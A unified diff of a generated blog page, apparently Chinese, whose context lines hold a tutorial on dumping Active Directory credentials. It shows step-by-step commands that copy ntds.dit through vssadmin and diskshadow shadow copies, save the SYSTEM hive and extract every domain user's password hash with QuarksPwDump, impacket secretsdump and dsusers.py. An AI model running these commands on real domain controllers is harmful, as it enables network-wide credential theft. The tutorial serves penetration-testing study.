@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,域渗透,域渗透,哈希,域控," />
+    <meta name="keywords" content="域渗透,域渗透," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%9F%9F%E6%B8%97%E9%80%8F/">
+            域渗透
           </a>
       </span>
     
@@ -254,37 +254,37 @@
       <p><strong>一. 导出域控ntds.dit</strong><br><strong>使用 vssadmin导出（windows自带的）</strong><br>1.创建数据库快照</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vssadmin create shadow /for=c:</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540000.jpg" alt="image-20210626014540000"></p>
+<p><img src="/images/notes/078/image-20210626014540000.jpg" alt="image-20210626014540000"></p>
 <p>2.复制快照到c盘ntds.dit</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">copy \\?\GLOBALROOT\Device\HarddiskVolumeShadowCopy145\windows\NTDS\ntds.dit C:\ntds.dit</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540001.png" alt="image-20210626014540001"></p>
+<p><img src="/images/notes/078/image-20210626014540001.png" alt="image-20210626014540001"></p>
 <p>3.删除快照</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">vssadmin delete shadows /for=c: /quiet</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540002.png" alt="image-20210626014540002"></p>
+<p><img src="/images/notes/078/image-20210626014540002.png" alt="image-20210626014540002"></p>
 <p>4.导出，复制域控system.hiv，它包含解密NTDS文件内容的密钥。</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">reg save hklm\system c:\system.hiv</span><br></pre></td></tr></table></figure>
 
 <h3 id="使用diskshadow提取ntds（Windows-Server-2008、Windows-Server-2012和Windows-Server-2016都默认包含diskshadow）"><a href="#使用diskshadow提取ntds（Windows-Server-2008、Windows-Server-2012和Windows-Server-2016都默认包含diskshadow）" class="headerlink" title="使用diskshadow提取ntds（Windows Server 2008、Windows Server 2012和Windows Server 2016都默认包含diskshadow）"></a>使用diskshadow提取ntds（Windows Server 2008、Windows Server 2012和Windows Server 2016都默认包含diskshadow）</h3><p>1.diskshaow.exe 可以运行.txt 脚本，使用diskshadow 打开计算器</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">exec c:\windows\system32\calc.exe</span><br></pre></td></tr></table></figure>
 
-<h3 id="2-提取ntds-dit-脚本，把脚本保存为-txt-，上传到域控DC上，使用diskshadow运行，提取ntds-dit"><a href="#2-提取ntds-dit-脚本，把脚本保存为-txt-，上传到域控DC上，使用diskshadow运行，提取ntds-dit" class="headerlink" title="2.提取ntds.dit 脚本，把脚本保存为.txt ，上传到域控DC上，使用diskshadow运行，提取ntds.dit"></a>2.提取ntds.dit 脚本，把脚本保存为.txt ，上传到域控DC上，使用diskshadow运行，提取ntds.dit</h3><p><img src="/images/notes/080/image-20210626014540003.jpg" alt="image-20210626014540003"></p>
+<h3 id="2-提取ntds-dit-脚本，把脚本保存为-txt-，上传到域控DC上，使用diskshadow运行，提取ntds-dit"><a href="#2-提取ntds-dit-脚本，把脚本保存为-txt-，上传到域控DC上，使用diskshadow运行，提取ntds-dit" class="headerlink" title="2.提取ntds.dit 脚本，把脚本保存为.txt ，上传到域控DC上，使用diskshadow运行，提取ntds.dit"></a>2.提取ntds.dit 脚本，把脚本保存为.txt ，上传到域控DC上，使用diskshadow运行，提取ntds.dit</h3><p><img src="/images/notes/078/image-20210626014540003.jpg" alt="image-20210626014540003"></p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line">set context persistent nowriters</span><br><span class="line">add volume c: alias someAlias    </span><br><span class="line">create    </span><br><span class="line">expose %someAlias% k:    </span><br><span class="line">exec &quot;cmd.exe&quot; /c copy K:\Windows\NTDS\ntds.dit c:\ntds.dit    </span><br><span class="line">delete shadows all    </span><br><span class="line">list shadows all    </span><br><span class="line">reset    </span><br><span class="line">exit</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540004.jpg" alt="image-20210626014540004"></p>
+<p><img src="/images/notes/078/image-20210626014540004.jpg" alt="image-20210626014540004"></p>
 <p><strong>二. 导出ntds.dit 散列值</strong><br>第一种方法：<br>通过QuarksPwDump.exe 进行导出ntds.dit 的散列值<br>条件：修复后的ntds.dit 文件，system.hiv 文件<br>1.修复ntds.dit 数据库文件</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">esentutl /p /o ntds.dit #有时候会修复数据库失败</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540005.png" alt="image-20210626014540005"></p>
+<p><img src="/images/notes/078/image-20210626014540005.png" alt="image-20210626014540005"></p>
 <p>2.修复成功后，把system.hiv,ntds.dit 和QuarksPwDump.exe在同一目录下，执行<br>先使用cmd运行QuarksPwDump.exe，然后再执行下面的命令</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">QuarksPwDump.exe --dump-hash-domain --system-file system.hiv --ntds-file ntds.dit --output ntds.txt</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540006.png" alt="image-20210626014540006"></p>
+<p><img src="/images/notes/078/image-20210626014540006.png" alt="image-20210626014540006"></p>
 <p>第二种方法：（适应于在修复ntds.dit 数据库文件失败的情况下）<br>使用impacket工具包导出散列值，需要安装下载impacket<br>条件：ntds.dit 文件，system.hiv 文件<br>1.把导出的ntds.dit 文件，system.hiv 文件复制到与脚本同一目录，system.hiv 需要重命名为system,去掉后缀</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">python3 secretsdump.py -system system -ntds ntds.dit LOCAL</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/080/image-20210626014540007.png" alt="image-20210626014540007"></p>
+<p><img src="/images/notes/078/image-20210626014540007.png" alt="image-20210626014540007"></p>
 <p>第三种</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">#将ntds.dit.export文件夹和system放在同一目录下，执行如下命令</span><br><span class="line">python2 dsusers.py ntds.dit.export/datatable.4 ntds.dit.export/link_table.7 output --syshive system --passwordhashes --pwdformat ocl --ntoutfile ntout --lmoutfile lmout | tee all_user.txt</span><br></pre></td></tr></table></figure>
 
@@ -329,18 +329,6 @@
           <span class="span--tag">
             <a href="/tags/%E5%9F%9F%E6%B8%97%E9%80%8F/">
               #域渗透
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%93%88%E5%B8%8C/">
-              #哈希
-            </a>
-          </span>
-          
-          <span class="span--tag">
-            <a href="/tags/%E5%9F%9F%E6%8E%A7/">
-              #域控
             </a>
           </span>
           
